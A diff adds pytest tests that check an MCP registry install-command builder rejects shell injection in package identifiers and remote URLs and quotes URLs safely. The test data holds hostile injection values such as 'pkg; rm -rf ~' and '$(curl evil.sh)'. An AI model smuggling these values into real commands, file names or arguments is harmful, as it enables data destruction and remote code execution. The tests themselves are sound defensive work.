@@ -152,3 +152,26 @@ def test_hosting_namespace_is_never_official():
     rec = registry_record(_registry_item("ai.smithery/someone-server"), frozenset({"ai.smithery"}))
     assert rec.verification == "community"
     assert rec.evidence[0].type == "mcp_registry_hosting_namespace"
+
+
+@pytest.mark.parametrize("ident", ["pkg; rm -rf ~", "$(curl evil.sh)", "`id`", "a|b", "pkg && x", "-rf", "x y"])
+def test_install_command_rejects_shell_metacharacters_in_package(ident):
+    rec = registry_record(_registry_item("io.github.a/b", packages=[{"registryType": "npm", "identifier": ident}]))
+    assert rec.install_command is None
+
+
+@pytest.mark.parametrize("url", ["https://x.test/mcp;id", "https://x.test/$(id)", "https://x.test/a b", "https://x.test/`id`"])
+def test_install_command_rejects_unsafe_remote_urls(url):
+    rec = registry_record(_registry_item("io.github.a/b", remotes=[{"type": "streamable-http", "url": url}]))
+    assert rec.install_command is None
+
+
+def test_install_command_sanitises_server_short_name():
+    rec = registry_record(_registry_item("io.github.a/b;id", packages=[{"registryType": "npm", "identifier": "@a/b"}]))
+    assert rec.install_command == "claude mcp add b-id -- npx -y @a/b"
+
+
+def test_remote_url_with_query_is_shell_quoted():
+    rec = registry_record(_registry_item("io.github.a/b", remotes=[{"type": "streamable-http",
+                                                                     "url": "https://x.test/mcp?a=1&b=2"}]))
+    assert rec.install_command == "claude mcp add --transport http b 'https://x.test/mcp?a=1&b=2'"
